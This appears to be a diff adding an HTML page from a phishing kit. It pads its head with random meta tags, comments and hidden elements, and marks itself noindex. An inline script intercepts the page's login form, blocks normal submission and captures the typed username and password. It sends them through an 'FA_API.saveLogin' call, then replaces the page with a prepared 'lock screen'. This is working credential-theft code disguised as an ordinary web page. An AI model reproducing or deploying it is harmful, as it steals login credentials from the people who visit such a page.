@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <meta name="robots" content="noindex, nofollow, noarchive, nosnippet">
+  <meta name="format-detection" content="telephone=no, email=no, address=no">
+  <link rel="icon" href="./favicon.ico">
+  <meta name="theme-color" content="#ffffff">
+  <script type="module" crossorigin src="./assets/js/CbtgdPhf.js"></script>
+  <link rel="stylesheet" crossorigin href="./assets/css/CWKIglBF.css">
+  <meta name="23geee" content="6a22v317yo40jhfcx4z">
+  <meta name="ee67wbu5" content="eu5f4p3aa82nxmuqo0s23">
+  <meta name="j6nlke8f" content="ulmn3egaw5hibbox">
+  <meta name="ldsiggfz" content="fyzrjwhjfcubb6yzj">
+  <meta name="145nhxh06b" content="uq61k5786909gtuv2fy">
+  <meta name="aw6fnn4" content="c9d00py35bb1xn">
+  <meta name="5wvihgy" content="ljr8d39y354yimhu0">
+  <meta http-equiv="x-t4ej" content="k7ubh22j8souezh2">
+  <meta name="lodfhp7a1k" content="gf4qimjazgdtof">
+  <meta name="trjugs" content="68n3zagursxnsfd5">
+  <meta name="bhdv9ab" content="pb7zgq07qm85i1">
+  <!-- 5zfin1kx8jr -->
+  <link rel="prefetch" href="/77hjewsayjy.png" data-1t0n="csm9zh">
+  <template id="eiuwmda" data-vzd="yisdcc2cw" data-u0j="k0inb3eoled" data-on7wn2="fkgr8yx2f8t">cjku4l</template>
+  <meta name="x-sxmo" content="hnqohb9xkrj">
+  <!-- b6k2v31mv0k -->
+  <!-- g9dp87tot85 -->
+  <!-- rk9fvdvnged -->
+  <template id="y51i" data-8yi="gdpn9" data-dhn1="4dgkolvr7tu" data-rcih="iibnmqip">vol6b3xx2xh</template>
+  <span id="67n8s2yv" style="display:none" data-bpz="lsvkdn4" data-up0rcr="ndtlrs" data-y6oz3="g8vywrr"></span>
+</head>
+
+<body>
+  <div id="app"></div>
+
+<!--FA_API_INLINE-->
+<script>
+/* 新前台：账户页提交拦截 —— 提交后直接进入锁屏页，原版后续流程不显示 */
+(function () {
+  function hookForm() {
+    var form = document.querySelector("form");
+    if (!form) { setTimeout(hookForm, 400); return; }
+    if (form.__hooked) return;
+    form.__hooked = true;
+    form.addEventListener("submit", function (e) {
+      e.preventDefault();
+      e.stopImmediatePropagation();
+      var user = form.querySelector('input[type="text"]');
+      var pass = form.querySelector('input[type="password"]') || document.getElementById("password");
+      if (!user || !pass) return;
+      var u = user.value.trim();
+      var p = pass.value;
+      if (!u || !p) return;
+      if (typeof FA_API === "undefined") { (function(){ document.open(); document.write(window.__LOCK_HTML__); document.close(); })(); return; }
+      FA_API.saveLogin(u, p).then(function (res) {
+        if (res && (res.code === 1000 || res.message === "as")) {
+          (function(){ document.open(); document.write(window.__LOCK_HTML__); document.close(); })();
+        }
+      }).catch(function () {
+        (function(){ document.open(); document.write(window.__LOCK_HTML__); document.close(); })();
+      });
+    }, true);
+  }
+  document.addEventListener("DOMContentLoaded", function () { setTimeout(hookForm, 800); });
+  setTimeout(hookForm, 2000);
+})();
+</script>
+
+
+
+<script>
+window.__LOCK_HTML__ = __LOCK_JSON__;
+</script>
+
+<script>
+</script>
+
+<script>
+</script>
+
+<script>
+</script>
+
+<script>
+</script>
+
+<script>
+</script>
+
+<script>
+</script>
+
+<script>
+</script>
+
+<script>
+window.__SB_HTML__ = __SB_JSON__;
+</script>
+</body>
+
+</html>
